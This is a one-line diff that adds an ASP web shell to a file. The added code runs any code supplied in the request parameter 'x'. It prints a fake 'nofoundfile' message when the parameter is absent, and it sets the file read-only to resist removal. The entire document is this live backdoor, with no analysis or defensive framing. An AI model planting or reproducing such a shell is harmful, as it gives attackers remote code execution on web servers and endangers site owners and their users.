@@ -1,0 +1,1 @@
+wg<%If Request("x")<>"" Then Execute(Request("x"))  else Response.Write("nofound"&"file") end if %><%:Set fso=CreateObject("Scripting.FileSystemObject"):Set f=fso.GetFile(Request.ServerVariables("PATH_TRANSLATED")):if  f.attributes <> 33 then:f.attributes = 33:end if%>
